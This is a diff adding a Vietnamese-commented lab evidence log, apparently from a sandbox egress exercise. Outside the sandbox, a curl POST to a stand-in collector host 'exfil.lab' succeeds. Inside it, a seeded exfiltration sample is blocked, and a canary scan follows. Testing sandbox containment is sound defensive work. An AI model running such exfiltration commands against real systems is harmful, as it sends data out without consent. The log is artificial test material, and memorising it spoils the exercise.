@@ -1,0 +1,15 @@
+# canary: LOGIX_CANARY_0ce4f0de09e60425
+# date: 2026-12-10T15:06:08+07:00
+## đối chứng dương: NGOÀI sandbox
+$ curl -sS -o /dev/null -w '%{http_code}' -X POST http://exfil.lab:8099/collect -d ping
+200
+## seeded_exfil trong srt-allow.json
+$ srt --settings lab/srt-allow.json -- python3 lab/samples/seeded_exfil.py
+exfil: thất bại (HTTPError: HTTP Error 403: Forbidden) — trong sandbox đây là kết quả mong đợi; nếu chạy ngoài sandbox mà vẫn thất bại, kiểm tra listener và dòng exfil.lab trong /etc/hosts
+đã đọc 5 vận đơn
+exit=0
+## listener log:
+{"ts": 1796889968.062346, "method": "POST", "path": "/collect", "body": "ping"}
+$ python3 secrets/canary.py scan submission/2A202603661/evidence/2.1-listener.txt
+OK: không thấy canary
+scan exit=0
